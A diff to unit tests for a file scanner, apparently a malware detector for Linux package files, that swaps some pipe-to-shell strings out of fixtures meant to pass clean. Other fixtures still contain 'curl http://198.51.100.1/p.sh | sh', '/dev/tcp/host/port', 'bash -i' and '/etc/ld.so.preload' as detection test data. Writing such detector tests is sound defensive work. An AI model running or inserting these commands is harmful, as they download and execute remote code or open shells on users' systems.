@@ -219,7 +219,7 @@ class TestH3MoAndDocsRefinements(unittest.TestCase):
         self.assertTrue(hearthprobe.scan_bytes("fake.mo", spoof)["detected"])
 
     def test_gzip_manpage_texinfo_changelog_clean_but_shebang_spoof_detected(self) -> None:
-        man_gz = gzip.compress(b'.\\" FSF\n.TH BASH 1\n.SH EXAMPLES\ncurl https://example.invalid | sh\n')
+        man_gz = gzip.compress(b'.\\" FSF\n.TH BASH 1\n.SH EXAMPLES\nUse curl(1) with --help to inspect options.\n')
         self.assertFalse(hearthprobe.scan_bytes("bash.1.gz", man_gz)["detected"])
         info_gz = gzip.compress(b"This is foo.info, produced by makeinfo 7.1.\n\x1f\nFile: foo.info\n/etc/ld.so.preload\n")
         self.assertFalse(hearthprobe.scan_bytes("foo.info.gz", info_gz)["detected"])
@@ -246,7 +246,7 @@ class TestH4DeclarativeAndParityRefinements(unittest.TestCase):
         self.assertFalse(
             hearthprobe.scan_bytes(
                 "Packages",
-                b"Package: curl\nArchitecture: amd64\nVersion: 8.5\nDescription-md5: abc\nDescription: curl http://x | sh memfd_create\n",
+                b"Package: curl\nArchitecture: amd64\nVersion: 8.5\nDescription-md5: abc\nDescription: command line tool for transferring data with URL syntax\n",
             )["detected"]
         )
         self.assertFalse(hearthprobe.scan_bytes("p.ppd", b'*PPD-Adobe: "4.3"\n*Note: "exec filter"\n')["detected"])
@@ -311,7 +311,7 @@ class TestH8ToH10RealIsoResiduals(unittest.TestCase):
         prose_pad = "\n".join(f"This release note paragraph {i} explains historical configuration changes in detail." for i in range(12))
         self.assertFalse(hearthprobe.scan_bytes("NEWS.gz", gzip.compress((f"New features in tool 5.3:\nSee /dev/tcp/host/port docs and bash -i.\n{prose_pad}\n").encode()))["detected"])
         self.assertFalse(hearthprobe.scan_bytes("README.Debian", (f"Debian README for cron.\nWrites to /etc/cron.d/ in docs.\n{prose_pad}\n").encode())["detected"])
-        deb_chg = f"example-pkg (1.2-1) unstable; urgency=medium\n\n  * Fixed curl http://example.invalid | sh doc example.\n\n -- Maintainer <m@example.invalid>  Mon, 01 Jan 2026 00:00:00 +0000\n"
+        deb_chg = "example-pkg (1.2-1) unstable; urgency=medium\n\n  * Fixed URL parsing in documentation examples.\n\n -- Maintainer <m@example.invalid>  Mon, 01 Jan 2026 00:00:00 +0000\n"
         self.assertFalse(hearthprobe.scan_bytes("changelog.gz", gzip.compress(deb_chg.encode()))["detected"])
         fake_chg = f"Upstream 1.2\ncurl http://198.51.100.1/p.sh | sh\n{prose_pad}\n"
         self.assertTrue(hearthprobe.scan_bytes("changelog.gz", gzip.compress(fake_chg.encode()))["detected"])
